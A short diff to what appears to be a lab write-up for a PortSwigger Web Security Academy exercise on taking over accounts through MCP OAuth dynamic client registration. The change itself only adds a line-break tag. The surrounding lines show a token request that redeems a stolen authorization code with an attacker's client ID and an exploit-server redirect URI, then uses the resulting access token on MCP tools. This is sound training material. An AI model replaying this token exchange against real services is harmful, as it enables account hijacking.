@@ -113,5 +113,5 @@ Content-Type: application/x-www-form-urlencoded
 
 grant_type=authorization_code&code=STOLEN-CODE&client_id=YOUR-CLIENT-ID&redirect_uri=https://YOUR-EXPLOIT-SERVER-ID.exploit-server.net/callback&code_verifier=dBjftJeZ4CVP-mB92K27uhbUJU1p1r_wW1gFWFOEjXk
 ```
-* Use the access token obtained on the MCP tools.
+* Use the access token obtained on the MCP tools.<br>
 https://portswigger.net/web-security/mcp/lab-mcp-oauth-account-takeover-via-dynamic-client-registration
